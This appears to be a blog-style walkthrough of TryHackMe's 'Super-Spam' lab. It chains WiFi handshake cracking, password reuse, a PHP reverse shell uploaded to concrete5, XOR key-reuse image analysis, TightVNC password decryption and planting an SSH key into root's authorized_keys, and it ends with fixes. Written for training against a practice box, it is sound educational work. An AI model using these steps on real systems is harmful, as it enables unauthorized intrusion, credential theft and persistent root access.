@@ -1,0 +1,215 @@
+---
+title: 'Super-Spam'
+description: 'A walkthrough of TryHackMe''s Super-Spam — a cracked WiFi handshake and password reuse unlock a concrete5 admin panel whose file-type allowlist gets bypassed for a PHP shell, a reused XOR key across ten stego images leaks a password for SSH, and root''s DES-"encrypted" VNC password hands over a desktop used to plant an SSH key.'
+date: 2026-07-27
+platform: tryhackme
+room: 'Super-Spam'
+roomUrl: 'https://tryhackme.com/room/superspamr'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'wifi-sniffing'
+  - 'steganography'
+  - 'crypto'
+  - 'password-cracking'
+  - 'file-upload'
+  - 'ssh'
+  - 'privesc'
+vulnClasses:
+  - 'cleartext wireless credentials'
+  - 'password reuse'
+  - 'unrestricted file upload'
+  - 'reversible secret storage'
+  - 'stream cipher key reuse'
+translation: done
+draft: false
+---
+
+## **Super-Spam — A Cracked WiFi Handshake, a Reused XOR Key, and a DES-"Encrypted" VNC Password Lead to Root**
+
+_A walkthrough of TryHackMe's "Super-Spam" room. Packet captures left on an anonymous FTP share hand over a WiFi password, which turns out to be reused on a CMS login that a file-type allowlist can't actually stop. From inside, ten "encrypted" images turn out to share the same XOR key, leaking a second password just by comparing them against each other. The final root compromise doesn't need a single exploit — it decrypts a VNC password file with a publicly known, fixed DES key and simply logs in to root's own desktop._
+
+> Super-Spam is an authorized training room on TryHackMe; every step below was performed against a legal practice target. Flags and every recovered password are redacted. Values shown as `<redacted>` are real on the box but withheld here.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Anonymous FTP leaks a folder of packet captures — one is tried against an **NTLMv2** handshake with `hashcat`, which cracks but turns out to be a dead end against every other service — another (`SamsNetwork.cap`) is a full **WPA handshake**, cracked with `aircrack-ng` + `rockyou.txt` to recover the WiFi password outright → that password is **reused** as a concrete5 CMS login once matched against a username from a blog post → concrete5 blocks `.php` uploads by extension, but an **admin can edit the allowed file-types list itself**, re-enabling PHP and handing over a shell as `www-data` → a note in a user's home directory describes a **reused XOR key** across ten "encrypted" images; comparing the least-obscured one against another with the same key by eye (and confirming programmatically) recovers a second, different password → that password works directly over **SSH**, no web shell needed (flag 1) → the new user has no useful `sudo` rights, but owns a DES-scrambled file that turns out to be **root's own TightVNC password**, reversible with the protocol's fixed, publicly known key → VNC into **root's live desktop** on port 5901, open a terminal inside that GUI session, generate a fresh SSH keypair, and drop the public half into `/root/.ssh/authorized_keys` — instant, persistent SSH access as root (flag 2/root).
+
+Five unrelated weaknesses — a sniffable WiFi network, password reuse, a CMS allowlist an admin can edit, a reused stream-cipher key, and a 1990s "encryption" scheme with a fixed key — chained end to end with no binary exploitation anywhere.
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+```
+
+```text
+80/tcp   open  http   Apache 2.4.x -> concrete5 8.5.2
+4012/tcp open  ssh    OpenSSH
+4019/tcp open  ftp    vsftpd (anonymous login allowed)
+5901/tcp open  vnc    TightVNC
+6001/tcp open  X11    (access denied)
+```
+
+Non-standard ports for SSH and FTP are a hint the box is layered differently from a default install; anonymous FTP and an open VNC port are both worth a look before touching the web app.
+
+### **The vulnerability: three different "this isn't actually a secret" mistakes, chained**
+
+<Callout type="insight">
+
+Nothing here is a single CVE. It's three separate assumptions that turned out to be false: that a WiFi password is only usable on the WiFi network, that ten "encrypted" images each have their own key, and that a VNC password file is opaque just because it's binary. Each one, cracked individually, hands over the next foothold.
+
+</Callout>
+
+### **Step 1 — anonymous FTP leaks packet captures; one handshake cracks the WiFi password**
+
+```text
+ftp $IP 4019
+# Name: anonymous, no password
+ls
+IDS_logs/
+```
+
+`IDS_logs/` holds a `note.txt`, several `.pcap` files, and a `.cap` directory. One capture contains **NTLMv2** authentication attempts; cracking it with `hashcat -m 5600` against `rockyou.txt` does recover a working hash — but the resulting credentials don't open VNC, SSH, or the CMS admin panel on this box. That path is a genuine dead end here and worth abandoning quickly rather than forcing it.
+
+`SamsNetwork.cap` is a different animal: a full **WPA four-way handshake**. `aircrack-ng` against the same wordlist recovers the actual network password:
+
+```text
+aircrack-ng -w rockyou.txt SamsNetwork.cap
+...
+KEY FOUND! [ <redacted> ]
+```
+
+### **Step 2 — password reuse turns a WiFi password into a CMS login**
+
+The FTP notes and the site's own blog posts name a user, `donald_dump`. The cracked WiFi password — reused, not rotated, across completely different systems — logs straight into the concrete5 admin panel as that user.
+
+### **Step 3 — concrete5's own admin settings disable its upload filter**
+
+Uploading a PHP reverse shell directly through the file manager fails with an "invalid file extension" error — concrete5 whitelists allowed upload types by design. But that whitelist is itself just an **admin-editable setting**, and `donald_dump`'s account has the rights to change it:
+
+```text
+Dashboard -> System & Settings -> Files -> Allowed File Types
+# add: php
+```
+
+With `php` added to the allowlist, the same reverse shell uploads and executes cleanly:
+
+```text
+nc -lvnp 4444
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP]
+$ whoami
+www-data
+```
+
+### **Step 4 — a reused XOR key across ten images leaks a second password**
+
+`/home/lucy_loser/.MessagesBackupToGalactic` holds ten images (`c1.png` ... `c10.png`, plus `d.png`) and a note explaining the mistake behind them: the same XOR key was used to "encrypt" every image in the set.
+
+<Callout type="insight">
+
+**Reusing a stream-cipher key is catastrophic, not just risky.** XOR two images encrypted under the _same_ key together and the key cancels out entirely — what's left is the two plaintexts XORed with each other, which for images with blank or low-detail regions is often readable directly. `d.png` has the least visual noise of the set, so it's the fastest way in: zooming into it in an image viewer shows legible text bleeding straight through the "encryption." A quick programmatic XOR of two different pairs (`c8.png` against `c4.png`, using the note's own `xored.py`) confirms the same text independently.
+
+</Callout>
+
+```text
+python3 xored.py c8.png c4.png
+# recovers readable overlapping plaintext confirming the message
+```
+
+The recovered message, addressed from "Super Spam" to "Favaeull" (Lucy), contains a new password: `<redacted>`.
+
+### **Step 5 — the recovered password logs in directly over SSH**
+
+```text
+ssh donalddump@$IP -p 4012
+# Password: <redacted>
+donalddump@ubuntu:~$ cat user.txt
+thm{<redacted>}
+```
+
+No web shell needed for this foothold at all — the stego-leaked password is a cleaner, fully interactive login on its own.
+
+### **Step 6 — root's VNC password is "encrypted" with a fixed, public key**
+
+`sudo -l` for `donalddump` comes back empty, but a `linPEAS` sweep spots an `Xtightvnc` process running as **root**, launched with `-rfbauth /root/.vnc/passwd` — a readable, DES-scrambled credentials file.
+
+<Callout type="insight">
+
+TightVNC's password "encryption" is a textbook example of security through obscurity: it's DES encryption of the password using a **single fixed key hardcoded into every VNC client and server**, published for decades. The file isn't protected by a secret at all — anyone with the bytes and the well-known key (as implemented by the `vncpwd` tool) can recover the plaintext password instantly.
+
+</Callout>
+
+```text
+donalddump@ubuntu:~$ cp /root/.vnc/passwd /tmp/passwd
+# transfer passwd locally, then:
+vncpwd passwd
+Password: <redacted>
+```
+
+### **Step 7 — VNC into root's desktop, plant an SSH key, done**
+
+```text
+vncviewer $IP:5901
+# Password: <redacted>
+```
+
+The session connects straight into **root's own live X desktop**. From a terminal opened inside that GUI:
+
+```text
+ssh-keygen -t rsa -f /tmp/newkey
+cat /tmp/newkey.pub >> /root/.ssh/authorized_keys
+# serve /tmp/newkey out, e.g. python3 -m http.server, then fetch it from the attacker box
+```
+
+```text
+chmod 600 newkey
+ssh -i newkey root@$IP -p 4012
+root@ubuntu:~# cat root.txt
+thm{<redacted>}
+```
+
+A GUI session is just as good as a shell once it's root's — planting your own key turns a one-off VNC login into durable SSH access.
+
+Sniffable WiFi → cracked handshake → reused password → admin-editable upload filter → www-data → reused XOR key → leaked password → SSH as donalddump → fixed-key "encrypted" VNC password → root's desktop → planted SSH key → root.
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) for the overall chain, which ends in root with no binary exploit anywhere:
+
+- **A sniffable WiFi network with a crackable password** was the root cause of every subsequent compromise — nothing downstream required network access at all once the password was reused elsewhere.
+- **Password reuse across a WiFi network and a CMS login** turned a local wireless attack into full web-application compromise.
+- **A CMS "security control" that the compromised account could itself edit** (the file-type allowlist) was never a real control for an authenticated attacker.
+- **A reused stream-cipher key** destroyed the confidentiality of ten supposedly "encrypted" images at once.
+- **A fixed-key "encryption" scheme protecting a root credential** gave full desktop access to anyone who could read one file.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Use WPA2/WPA3 with a long, random passphrase** and rotate it if a handshake capture is ever suspected.
+2. **Never reuse a password across systems**, especially not between a network credential and an application login — a password manager generating unique secrets per service closes this immediately.
+3. **Treat upload-allowlist settings as a security boundary that ordinary admin accounts shouldn't be able to widen** — require a higher-privilege role (or a separate, audited change) to add executable extensions to an allowlist.
+4. **Never reuse a key for more than one message or file under any stream cipher, including XOR.** Use a proper authenticated encryption scheme (e.g. AES-GCM) with a fresh key or nonce per object.
+5. **Retire TightVNC's classic DES-with-fixed-key authentication entirely.** Use VNC only over SSH tunnels or VPNs, with the server itself requiring strong, modern authentication — never trust a VNC password file to keep a secret on its own.
+
+</Callout>
+
+### **Takeaways**
+
+- **A WiFi password is a password, full stop.** Treat it with the same hygiene as any other credential, because attackers will.
+- **A security control an attacker can edit from inside isn't a control.** If the account that's supposed to be restricted can also loosen the restriction, the restriction was cosmetic.
+- **Key reuse under XOR (or any stream cipher) doesn't degrade security — it erases it.** Two ciphertexts under the same key are one broken cipher, not two separately-weak ones.
+- **"It's encrypted" means nothing without naming the key and the algorithm.** A fixed, decades-old, publicly documented key protects nothing at all.
+
+Thanks for reading. Super-Spam strings together a sniffable network, a lazily reused password, an admin setting mistaken for a security boundary, a cryptography mistake, and a protocol that was never really encrypted — into one complete anonymous-to-root chain.
